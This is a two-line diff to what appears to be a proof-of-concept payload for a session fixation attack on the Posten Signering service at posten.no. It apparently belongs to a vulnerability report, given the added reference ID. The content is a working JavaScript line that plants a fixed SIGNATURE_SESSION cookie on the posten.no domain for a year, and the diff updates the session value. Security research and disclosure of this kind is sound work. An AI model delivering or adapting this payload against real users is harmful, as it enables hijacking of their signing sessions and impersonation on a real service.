@@ -1,2 +1,2 @@
-// PoC payload - Posten Signering session fixation delivery
-document.cookie="SIGNATURE_SESSION=e8d62d08-18a0-48ed-abe7-439f3e57145d;domain=posten.no;path=/;max-age=31536000;secure";
+// PoC payload - Posten Signering session fixation delivery (POSTENBRINGAS-PO9RQKWI)
+document.cookie="SIGNATURE_SESSION=cdc6e200-ec2f-43ca-a4da-2e1408454577;domain=posten.no;path=/;max-age=31536000;secure";
